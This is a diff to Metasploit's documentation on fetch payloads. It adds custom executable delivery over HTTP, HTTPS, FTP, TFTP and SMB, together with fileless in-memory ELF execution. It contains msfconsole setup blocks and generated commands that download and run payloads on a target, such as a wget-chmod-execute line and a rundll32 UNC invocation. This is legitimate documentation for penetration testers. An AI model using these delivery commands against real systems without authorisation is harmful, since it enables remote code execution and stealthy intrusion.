@@ -24,7 +24,7 @@ cURL, or Certutil.
 
 ## Organization
 Unlike Command Stagers which are organized by binary, Fetch Payloads are organized by server. Currently, we support
-HTTP, HTTPS, SMB, and TFTP servers.  Once you select a fetch payload, you can select the binary you'd like to run on the
+HTTP, HTTPS, FTP, SMB, and TFTP servers. Once you select a fetch payload, you can select the binary you'd like to run on the
 remote host to download the served payload prior to execution.
 
 Here is the naming convention for fetch payloads:
@@ -36,6 +36,115 @@ For example:
 2. Serve the above served payload on an HTTPS server
 3. Start a served payload handler for the served payload to call back to
 4. Generate a command to execute on a remote host that will download the served payload and run it.
+
+Fetch payloads do not support `EXE::Custom`. That option disables the payload handler, which also prevents the fetch
+listener from starting. Remove any module or global `EXE::Custom` setting before using a fetch payload. Use the
+`custom` payloads below to supply an existing executable. Native executable/dropper targets and
+[[command stagers|How-to-use-command-stagers.md]] continue to support `EXE::Custom`.
+
+### Custom Executables
+
+Select `cmd/<platform>/<protocol>/<arch>/custom` to serve and execute an existing file. Set `PAYLOADFILE` to its absolute
+path on the machine running Metasploit. The fetch listener serves the original bytes without generating an executable,
+adding shellcode, or applying payload prepend stubs.
+
+The available combinations are:
+
+| Platform | Protocols | Architectures | Required file |
+| --- | --- | --- | --- |
+| Linux | `http`, `https`, `ftp`, `tftp` | `aarch64`, `armbe`, `armle`, `loongarch64`, `mips64`, `mipsbe`, `mipsle`, `ppc`, `ppc64`, `riscv32le`, `riscv64le`, `x64`, `x86` | ELF executable or position-independent executable |
+| Windows | `http`, `https`, `ftp` | `aarch64`, `x64`, `x86` | PE EXE |
+| Windows | `tftp` | `aarch64`, `x64` | PE EXE |
+| Windows | `smb` | `aarch64`, `x64` | PE DLL compatible with the SMB loader |
+
+The file must be nonempty and match the selected platform and architecture. Fetch validates the ELF or PE headers and
+rejects a mismatch before serving the file. These checks do not establish that the target has the file's required
+runtime, shared libraries, or other dependencies. Choose a fixed architecture; `multi/custom` is not supported.
+
+If the payloads do not appear after updating a source checkout, run `reload_all` in `msfconsole`, or use
+`msfvenom --refresh-cache -l payloads` to rebuild and list the module metadata.
+
+#### Generate a Linux Command and Start Its Listener
+
+Replace the example address with one the target can reach, and select a download client installed on the target:
+
+```msf
+use payload/cmd/linux/http/x64/custom
+set PAYLOADFILE /absolute/path/to/custom.elf
+set FETCH_SRVHOST 192.0.2.1
+set FETCH_SRVPORT 8080
+set FETCH_URIPATH custom-test
+set FETCH_COMMAND CURL
+set FetchHandlerDisable false
+generate -f raw
+to_handler
+```
+
+Run the command emitted by `generate -f raw` on the target after the listener starts. `to_handler` starts
+`exploit/multi/handler` as a job using the selected payload and its options. Alternatively, select the same custom
+payload in a compatible command-execution exploit and let the exploit deliver the command. Stop the listener with
+`jobs -k <job-id>` when it is no longer needed.
+
+Custom payloads have no reverse-session `LHOST` default, so `FETCH_SRVHOST` must be set explicitly. Keep
+`DisablePayloadHandler` and `FetchHandlerDisable` false when using the built-in listener. The fetch listener starts,
+but no callback listener or Metasploit session is created for the supplied file. The executable is responsible for
+its own output and behavior. Delivery options such as `FETCH_PIPE` and `FETCH_DELETE` still apply wherever the selected
+adapter exposes them.
+
+#### Windows EXE and SMB DLL
+
+For an EXE, select a matching Windows HTTP, HTTPS, FTP, or TFTP payload. For example:
+
+```msf
+use payload/cmd/windows/https/x64/custom
+set PAYLOADFILE /absolute/path/to/custom.exe
+set FETCH_SRVHOST 192.0.2.1
+set FETCH_URIPATH custom-exe
+set FETCH_COMMAND CURL
+generate -f raw
+to_handler
+```
+
+Windows SMB uses the existing `rundll32 \\server\share\file.dll,0` invocation. Supply a DLL that performs the intended
+work with that invocation, such as one that runs its code when the library is loaded. A normal EXE is rejected. The
+generated UNC path uses TCP port 445, and the target must be able to access the offered SMB share under its SMB policy.
+The built-in SMB fetch server allows guest authentication. Client policies that block guest access or require SMB
+signing can prevent the download, including the default policies on recent Windows releases. See Microsoft's
+[SMB security hardening documentation](https://learn.microsoft.com/en-us/windows-server/storage/file-server/smb-security-hardening)
+when diagnosing a failed connection.
+
+```msf
+use payload/cmd/windows/smb/x64/custom
+set PAYLOADFILE /absolute/path/to/custom.dll
+set FETCH_SRVHOST 192.0.2.1
+set FETCH_URIPATH custom-test
+set FETCH_FILENAME custom.dll
+generate -f raw
+to_handler
+```
+
+The generated SMB command is `rundll32 \\192.0.2.1\custom-test\custom.dll,0`.
+
+#### Fileless Linux Custom Payloads
+
+The existing `FETCH_FILELESS` modes also accept custom ELF files. Configure the matching Linux custom payload, then
+set one of the following values before generating its command:
+
+| Value | Behavior | Requirements |
+| --- | --- | --- |
+| `none` | Download the ELF to the configured destination and execute it | Writable destination |
+| `python3.8+` | Create an anonymous memory file, download the ELF into it, and execute it | Linux 3.17 or later and Python 3.8 or later with `os.memfd_create` |
+| `shell` | Use the architecture-specific shell loader to create an anonymous memory file | Linux 3.17 or later and a supported shell environment |
+| `shell-search` | Look for a writable anonymous memory file; use the normal disk download if none is found | Linux 3.17 or later; a writable destination for the fallback |
+
+For example, add `set FETCH_FILELESS python3.8+` to the Linux HTTP example above before `generate -f raw`. Select
+`shell` or `shell-search` when the target lacks a suitable Python installation. `shell-search` can leave the supplied
+ELF on disk when its fallback is used.
+
+The [custom payload documentation](https://github.com/rapid7/metasploit-framework/blob/master/documentation/modules/payload/custom.md)
+includes reproducible marker binaries and verification steps. The standalone `custom` payload can also emit a local
+file unchanged with `msfvenom -p custom PAYLOADFILE=/absolute/path/to/file -f raw`; use a fetch variant when a download
+command and listener are needed.
 
 ## Fetch Multi
 The Fetch Multi Arch payload (cmd/linux/http[s]/multi/<payload>) is a specific Linux Fetch payload type that identifies
@@ -82,9 +191,9 @@ msf payload(cmd/linux/http/x64/meterpreter/reverse_tcp) >
 ```
 
 ### Options
-`FETCH_COMMAND` is the binary we wish to run on the remote host to download the adapted payload.  Currently, the
-supported options are `CURL FTP TFTP TNFTP WGET` on Linux hosts and `CURL TFTP CERTUTIL` on Windows hosts.  We'll get
-into more details on the binaries later.
+`FETCH_COMMAND` is the binary we wish to run on the remote host to download the adapted payload. The available values
+depend on the selected protocol and platform; use `show options` to see the accepted clients. Linux clients include
+`CURL FTP GET TFTP TNFTP WGET`, and Windows clients include `CURL FTP TFTP CERTUTIL`. SMB uses `rundll32` directly.
 
 `FETCH_SRVHOST` is the IP where the server will listen.
 
@@ -104,9 +213,9 @@ a file handle it can write to. For that reason, the `shell-search` fetch command
 a standard fetch command as backup. This means that if the `shell-search` fetch command cannot find a suitable anonymous
 file handle, it executes the standard fetch command that downloads the adapted payload.
 
-`FETCH_FILENAME` is the name you'd like the executable payload saved as on the remote host.  This option is not
-supported by every binary and must end in `.exe` on Windows hosts.  The default value is random.
-This option is only available when `FETCH_FILELESS` is set to `none`
+`FETCH_FILENAME` is the name used for the served file. Ordinary Windows fetch commands append `.exe` when necessary;
+Windows SMB preserves the filename and defaults to `test.dll`. The default for other payloads is random. On Linux,
+this option is shown when `FETCH_FILELESS` is `none` and also supplies the destination for the `shell-search` fallback.
 
 `FETCH_PIPE` is a binary flag that will create a second resource containing the original fetch command to run and then
 will produce a much shorter command to run on the host that will download the original fetch command and pipe it
@@ -126,7 +235,10 @@ payload, we would see different options.
 
 ### Fileless Execution
 
-For Linux payloads, we support **fileless ELF execution** - this option is enabled with `FETCH_FILELESS`. Currently, this option can be the following values: `python3.8+`, `shell-search`, and `shell`. The basic idea behind all of them is the same: execute the payload from an anonymous file handle, which should never touch a disk, thereby adding a layer of stealth. 
+Linux payloads, including custom ELF payloads, support fileless execution through `FETCH_FILELESS`. Its default is
+`none`; the other values are `python3.8+`, `shell-search`, and `shell`. These modes attempt to execute the ELF from an
+anonymous file handle. `shell-search` can fall back to downloading the executable to disk when it cannot find a
+suitable handle.
 
 The `shell-search` option searches for available anonymous file handles available on the system, copies the payload into the one it finds, and executes the payload from that handle. This method uses `POSIX` commands only so that it can be run in any shell. 
 
@@ -156,9 +268,9 @@ You can see the fetch payload generated:
 This command downloads the served payload, marks it as executable, and then executes it on the remote host.
 
 ### Starting the Fetch Server
-When you start the `Fetch Handler`, it starts both the server hosting the binary payload *and* the listener for the
-served payload.  With `verbose` set to `true`, you can see both the Fetch Handler and the Served Payload Handler are
-started:
+When you start the `Fetch Handler`, it starts the server hosting the binary payload and, when the served payload has
+a session handler, that handler as well. Custom executable payloads start only the fetch listener. With `verbose` set
+to `true`, you can see both handlers start for a reverse Meterpreter payload:
 ```msf
 msf payload(cmd/linux/http/x64/meterpreter/reverse_tcp) > to_handler
 [*] wget -qO ./YBybOrAmkV http://10.5.135.201:8000/3cP1jDrJ3uWM1WrsRx3HTw; chmod +x ./YBybOrAmkV; ./YBybOrAmkV &
@@ -202,8 +314,9 @@ msf payload(cmd/linux/http/x64/meterpreter/reverse_tcp) >
 One really nice thing about Fetch Payloads is that it gives you the ability to execute a binary payload very quickly,
 without relying on a session in framework or having to get a payload on target.  If you have a shell session or even a
 really odd situation where you can execute commands, you can get a session in framework quickly without having to upload
-a payload manually.  Just follow the steps above, and run the provided command.  Right now, the only thing we serve are
-Framework payloads, but in the future, expanding to serve and execute any executable binary would be relatively trivial.
+a payload manually. Follow the steps above and run the provided command. Select a standard Framework payload to open
+a session, or select a [custom executable payload](#custom-executables) to serve and run an existing EXE, ELF, or
+compatible Windows SMB DLL.
 
 ## Fetch Pipe
 If space is at a premium, you can use the `FETCH_PIPE` option.  When using `FETCH_PIPE`, the fetch server hosts two
@@ -301,7 +414,14 @@ like Fetch Payloads, you can simply add the `linux` value to the platform array:
 #### `CURL` 
 cURL comes pre-installed on Windows 10 and 11, and it is incredibly common on linux platforms and the options are very
 standardized across releases and platforms.  This makes cURL a good default choice for both Linux and Windows 
-targets.  All options and server protocol types are supported by the cURL command.
+targets. Fetch supports cURL with HTTP, HTTPS, and TFTP where the selected adapter offers `CURL`.
+
+#### `FTP`
+
+Fetch includes an FTP server. Linux `FTP` commands require a client that supports URL-style downloads; the supported
+clients can retrieve from FTP, HTTP, and HTTPS servers. Windows FTP payloads use `ftp.exe` with anonymous login and
+binary transfer, and require `FETCH_SRVPORT` to be `21`. FTP listeners serve each file once by default; set
+`FETCH_SRVONCE` to `false` when repeated downloads are needed.
 
 #### `TFTP` 
 The TFTP binary is useful only in edge cases because of a long list of limitations:
@@ -385,11 +505,6 @@ Certutil with the HTTPS protocol, the certificate must be correct and checked.  
 protocols.
 
 ### Linux Only
-#### `FTP`
-FTP is an old but useful binary.  While we support using the FTP binary, we do not have an FTP server.  Modern releases
-of FTP support both HTTP and HTTPS protocols.  Unfortunately, we only support these modern versions of inline FTP, so it
-may not be appropriate for older systems. 
-
 #### `TNFTP`
 TNFTP (not to be confused with TFTP) is a newer version of FTP.  It is exactly the same as modern FTP, but sometimes both the legacy FTP and TNFTP are
 present on a system, so the command will be `tnftp` rather than `ftp`.
